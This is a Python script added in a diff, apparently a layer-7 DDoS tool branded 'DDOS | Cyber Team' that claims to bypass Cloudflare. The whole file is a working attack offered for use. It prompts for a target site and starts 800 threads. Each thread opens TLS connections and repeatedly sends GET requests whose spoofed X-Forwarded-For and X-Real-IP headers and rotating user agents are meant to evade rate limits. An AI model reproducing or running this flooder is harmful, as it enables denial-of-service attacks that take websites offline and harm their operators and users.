@@ -1,0 +1,64 @@
+import socket, threading, random, ssl, os, sys, time
+def sanz_logo():
+    os.system('clear')
+    print("\033[91m")
+    print("      .---.      [ DDOS | Cyber Team ]")
+    print("     /  _  \     [ by: Nst_Xploit]")
+    print("    (  ( )  )    [ TARGET mode : L7 master ]")
+    print("     \  _  /     ")
+    print("      \   /      USER: vip ")
+    print("    _.'   '._    STATUS: BYPASS CF")
+    print("   /  {   }  \   ")
+    print("  ;    ' '    ;  BYPASSING LOGIC...")
+    print("\033[0m")
+
+sanz_logo()
+
+
+target_input = input("\033[92m[🔗] MASUKKAN URL (target.com): \033[0m")
+target = target_input.replace("https://", "").replace("http://", "").split('/')[0]
+
+
+thread_limit = 800 
+
+user_agents = [
+    "Mozilla/5.0 (Android 14; Mobile; rv:120.0) Gecko/120.0 Firefox/120.0",
+    "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Mobile Safari/537.36",
+    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36"
+]
+
+def kill_logic():
+    while True:
+        try:
+            
+            fake_ip = f"{random.randint(1,254)}.{random.randint(1,254)}.{random.randint(1,254)}.{random.randint(1,254)}"
+            
+            
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(3)
+            ctx = ssl.create_default_context()
+            
+            conn = ctx.wrap_socket(s, server_hostname=target)
+            conn.connect((target, 443))
+            
+            
+            header =  f"GET / HTTP/1.1\r\n"
+            header += f"Host: {target}\r\n"
+            header += f"X-Forwarded-For: {fake_ip}\r\n"
+            
+            header += f"X-Real-IP: {fake_ip}\r\n"
+            header += f"User-Agent: {random.choice(user_agents)}\r\n"
+            header += "Accept-Encoding: gzip, deflate\r\n"
+            header += "Connection: keep-alive\r\n\r\n"
+            
+            
+            for _ in range(15):
+                conn.send(header.encode())
+            
+            print(f"\033[91m[😈] Sedang berlangsung {target} | IP: {fake_ip}\033[0m")
+        except:
+            time.sleep(0.1)
+            
+for i in range(thread_limit):
+    t = threading.Thread(target=kill_logic)
+    t.start()
